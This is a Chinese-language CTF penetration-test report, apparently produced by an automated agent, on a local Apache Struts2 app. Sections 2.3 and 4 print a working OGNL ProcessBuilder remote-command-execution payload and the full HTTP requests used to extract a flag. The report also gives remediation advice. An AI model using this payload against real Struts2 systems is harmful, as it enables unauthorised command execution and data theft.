@@ -1,0 +1,273 @@
+# 渗透测试执行报告
+
+## 1. 概述
+
+### 1.1 任务背景
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32819/ |
+| 任务类型 | CTF 渗透测试 |
+| 用户提示 | Look at /tmp |
+| 执行时间 | 2026-12-09 16:30 - 16:42 |
+| 最终结果 | 成功获取 flag |
+
+### 1.2 执行计划
+
+任务采用递归式计划树分解为四个子任务，按串行依赖关系推进：
+
+1. **Task 1-1**: /tmp 目录定向深度搜索 -- 排查本地文件系统线索
+2. **Task 1-2**: 目标 Web 应用指纹与端点侦察 -- 识别技术栈与攻击面
+3. **Task 1-3**: 漏洞识别与针对性利用 -- 确认漏洞类型并提取 flag
+4. **Task 1-4**: Flag 验证与攻击路径归档 -- 格式校验、风险上报、交付物输出
+
+### 1.3 交付物
+
+**Flag 原文**:
+```
+flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}
+```
+
+---
+
+## 2. 子任务执行详情
+
+### 2.1 Task 1-1: /tmp 目录定向深度搜索
+
+**状态**: 已完成 | **工具调用**: 3 次 (全部成功)
+
+#### 执行过程
+
+对 /tmp 目录下 70839 个文件执行四种搜索策略：
+
+| 策略 | 命令方法 | 结果 |
+|------|----------|------|
+| 按大小降序 (排除噪声目录) | find /tmp -not -path '*/.org.chromium.*' ... -type f | 80+ 非系统文件，无一关联 32819 |
+| 按扩展名过滤 | find /tmp -name '*.py' -o -name '*.html' ... | 发现多个 .py/.txt 文件，均属其他端口题目 |
+| 按名称模式过滤 | find /tmp -iname 'flag*' ... | flag.txt(5B)、flag_from_container.txt(其他题) |
+| 关键词 grep | grep 搜索 CTF{/flag{/32819 | 无 32819 专属线索 |
+
+#### 关键发现
+
+- `/tmp/flag.txt`: 内容仅为字符串 "flag" (5 字节)，非 CTF 格式
+- `/tmp/flag_from_container.txt`: 包含 `flag{baf4424d-ac6a-478e-b0bc-bdc0cf3edd33}`，修改时间 5 月 27 日，无证据属于本题
+- `/tmp/extract_flag.py` 和 `/tmp/blind_read_flag.py`: 针对端口 32882 的 SSTI 盲注脚本，与目标 32819 无关
+- ShellCrash/CrashCore 中 51 处 "flag" 匹配: 二进制命令行参数解析代码，确认误报
+
+#### 结论
+
+/tmp 中不存在指向 32819 题目的有效线索。提示 "Look at /tmp" 实际指向目标容器内部的 /tmp 目录（需通过 RCE 执行 `cat /tmp/flag` 获取），而非本地文件系统。
+
+---
+
+### 2.2 Task 1-2: 目标 Web 应用指纹与端点侦察
+
+**状态**: 已完成 | **工具调用**: 3 次 (全部成功)
+
+#### 技术栈判定
+
+| 层级 | 组件 | 证据 |
+|------|------|------|
+| Web 服务器 | Apache Tomcat 9.0.62 | Server 响应头 |
+| 应用框架 | Apache Struts2 (Java) | URL 含 `.action` 后缀；`wwFormTable` CSS 类；404 页面 "There is no Action mapped for namespace [/] and action name" |
+
+#### 攻击面清单
+
+| 端点 | 方法 | 参数 | 状态码 | 说明 |
+|------|------|------|--------|------|
+| / | GET | - | 200 | 表单页面，含 textarea name="message" |
+| /sendMessageAction.action | POST | message | 200 | 唯一可达 Action，提交后回显 "Your message:" |
+
+#### 敏感路径探测
+
+19 个常见端点 (/robots.txt, /.env, /.git/HEAD, /admin, /flag, /api, /debug 等) 全部返回 404。
+
+#### 认证机制
+
+无显式登录/鉴权，仅 JSESSIONID Cookie 标识会话。
+
+#### 结论
+
+攻击面极窄 (单表单 POST 端点)，但 Struts2 历史存在多个 OGNL 注入 RCE。下一步应优先对 message 参数及请求头进行 OGNL 注入测试。
+
+---
+
+### 2.3 Task 1-3: 漏洞识别与针对性利用
+
+**状态**: 已完成 | **工具调用**: 17 次 (全部成功)
+
+#### 漏洞测试矩阵
+
+| 测试向量 | Payload 位置 | 结果 | 判定 |
+|----------|-------------|------|------|
+| message 参数 OGNL | POST body: `message=%{7*7}` | `<p>49</p>` | **漏洞确认** |
+| Content-Type 注入 (S2-045) | Header: `Content-Type: %{...}` | 基线 200 页面 | Patched |
+| Multipart filename 注入 (S2-046) | filename="%{...}" | 回显 StrutsUploadedFile 对象 | Patched |
+| Accept 头 OGNL | Header: `Accept: %{7*7}` | 基线响应 | 不可利用 |
+| devMode/debug console | ?debug=browser | 基线响应 | 未开启 |
+| 路径穿越 | message=../../../../etc/passwd | 回显原字符串 | 不可利用 |
+
+#### 漏洞确认过程
+
+**第一步 -- 求值点确认**:
+- 请求: `POST /sendMessageAction.action`，body: `message=%{7*7}`
+- 响应: `<p>49</p>` (Content-Length: 1038，基线 972)
+- 结论: message 参数在响应模板渲染时被 OGNL 引擎求值
+
+**第二步 -- 命令执行能力确认**:
+- 请求: `POST /sendMessageAction.action`，body: ProcessBuilder 链执行 `cat /flag`
+- 响应: `<p>cat: /flag: No such file or directory</p>`
+- 结论: `java.lang.ProcessBuilder` 未被 OGNL 沙箱限制，可执行任意系统命令
+
+**第三步 -- flag 文件定位**:
+- 请求: ProcessBuilder 执行 `bash -c 'ls -la /tmp'`
+- 响应: 目录列表显示 `-rw-r--r-- 1 root root 43 May 31 06:18 flag`
+- 结论: flag 文件位于容器内 `/tmp/flag`，43 字节
+
+**第四步 -- flag 提取**:
+- 请求: ProcessBuilder 执行 `bash -c 'cat /tmp/flag'`
+- 响应: `<p>flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}</p>`
+- 结论: flag 成功提取
+
+#### 关键 Payload
+
+```
+%{(#p=new java.lang.ProcessBuilder({"bash","-c","cat /tmp/flag"})).(#p.redirectErrorStream(true)).(#proc=#p.start()).(#s=new java.util.Scanner(#proc.getInputStream())).(#s.useDelimiter("\\A")).(#s.hasNext()?(#s.next()):"EMPTY")}
+```
+
+URL 编码后 (实际发送值):
+```
+%25%7B%28%23p%3Dnew+java.lang.ProcessBuilder%28%7B%22bash%22%2C%22-c%22%2C%22cat+%2Ftmp%2Fflag%22%7D%29%29.%28%23p.redirectErrorStream%28true%29%29.%28%23proc%3D%23p.start%28%29%29.%28%23s%3Dnew+java.util.Scanner%28%23proc.getInputStream%28%29%29%29.%28%23s.useDelimiter%28%22%5C%5CA%22%29%29.%28%23s.hasNext%28%29%3F%23s.next%28%29%3A%22EMPTY%22%29%7D
+```
+
+---
+
+### 2.4 Task 1-4: Flag 验证与攻击路径归档
+
+**状态**: 已完成 | **工具调用**: 1 次 (全部成功)
+
+#### Flag 格式校验
+
+| 校验项 | 结果 |
+|--------|------|
+| 前缀 | `flag{` 匹配 CTF 常见格式 |
+| 内部值 | `18bda514-8e51-45b5-86d6-e1cdf84ab406`，标准 UUID v4 格式 (32-4-4-4-12 hex) |
+| 长度 | 43 字节 (含末尾换行)，与 `ls -la` 显示的 43 字节一致 |
+
+#### 风险上报
+
+通过 `cybersecurity-risk` 工具落库，记录 ID: 611。
+
+| 字段 | 值 |
+|------|-----|
+| 标题 | Struts2 OGNL 表达式注入导致远程命令执行 |
+| 类型 | rce |
+| 严重性 | high |
+| 目标 | http://127.0.0.1:32819/sendMessageAction.action |
+| 触发参数 | message |
+
+---
+
+## 3. 漏洞技术分析
+
+### 3.1 漏洞类型
+
+Struts2 OGNL 表达式注入 (参数回显型强制求值)。该漏洞不属于已知 CVE 编号对应的标准攻击向量 (如 S2-045/S2-046)，而是应用开发者在响应模板中使用了 `<s:property value="message"/>` 配合 Struts2 的强制 OGNL 求值配置 (类似 S2-032 渲染期二次求值)，导致用户提交的 message 参数内容被 OGNL 引擎解析执行。
+
+### 3.2 攻击条件
+
+1. Struts2 应用使用参数绑定 Action 属性
+2. 响应 JSP/FreeMarker 模板中通过 `<s:property>` 标签回显用户输入
+3. OGNL 沙箱未限制 `java.lang.ProcessBuilder` 类 (或配置了 `allowStaticMethodAccess`)
+
+### 3.3 影响
+
+- 任意系统命令执行 (RCE)
+- 可读取容器内任意文件
+- 可作为横向渗透入口
+
+### 3.4 修复建议
+
+1. 升级 Struts2 至官方最新安全版本
+2. 模板回显用户输入时使用 `<s:property escapeHtml="true"/>` 或等价转义，禁止对参数值二次 OGNL 求值
+3. 配置 OGNL 沙箱白名单，禁用 `java.lang.ProcessBuilder`、`java.lang.Runtime` 等危险类
+4. 移除容器内敏感文件，降低命令执行后的影响面
+
+---
+
+## 4. 关键请求/响应记录
+
+### 4.1 OGNL 求值确认
+
+**请求**:
+```
+POST /sendMessageAction.action HTTP/1.1
+Host: 127.0.0.1:32819
+Content-Type: application/x-www-form-urlencoded
+
+message=%25%7B7%2A7%7D
+```
+
+**响应** (关键部分):
+```
+HTTP/1.1 200
+Content-Length: 1038
+
+<h2>Your message:</h2>
+<p>49</p>
+```
+
+### 4.2 Flag 提取
+
+**请求**:
+```
+POST /sendMessageAction.action HTTP/1.1
+Host: 127.0.0.1:32819
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 356
+
+message=%25%7B%28%23p%3Dnew+java.lang.ProcessBuilder%28%7B%22bash%22%2C%22-c%22%2C%22cat+/tmp/flag%22%7D%29%29.%28%23p.redirectErrorStream%28true%29%29.%28%23proc%3D%23p.start%28%29%29.%28%23s%3Dnew+java.util.Scanner%28%23proc.getInputStream%28%29%29%29.%28%23s.useDelimiter%28%22%5C%5CA%22%29%29.%28%23s.hasNext%28%29%3F%23s.next%28%29%3A%22EMPTY%22%29%7D
+```
+
+**响应** (关键部分):
+```
+HTTP/1.1 200
+Content-Length: 1079
+
+<h2>Your message:</h2>
+<p>flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}
+</p>
+```
+
+保存文件:
+- 请求报文: `/home/djx/yakit-projects/temp/http-request-4198186050.txt`
+- 响应报文: `/home/djx/yakit-projects/temp/http-response-715615668.txt`
+
+---
+
+## 5. 结论
+
+### 5.1 任务成果
+
+| 交付物 | 状态 |
+|--------|------|
+| Flag 原文 | `flag{18bda514-8e51-45b5-86d6-e1cdf84ab406}` |
+| 漏洞类型 | Struts2 OGNL 表达式注入 (参数回显型 RCE) |
+| 完整攻击路径 | 指纹识别 -> 端点发现 -> OGNL 求值确认 -> 命令执行 -> flag 提取 |
+| 风险上报 | 已完成 (ID: 611, severity: high) |
+
+### 5.2 执行统计
+
+| 指标 | 数值 |
+|------|------|
+| 子任务总数 | 4 |
+| 子任务完成率 | 100% (4/4) |
+| 工具调用总数 | 24 次 |
+| 工具调用成功率 | 100% |
+| 总耗时 | 约 12 分钟 |
+
+### 5.3 排除项说明
+
+- ShellCrash/CrashCore 中 51 处 "flag" 匹配: 代理程序二进制中命令行参数解析代码的关键字，非 CTF flag，已排除。
+- `/tmp/flag_from_container.txt` 中的 UUID: 其他容器残留，与本题无关。
+- S2-045/S2-046 传统 Struts2 RCE 向量: 目标已 patch，不适用。
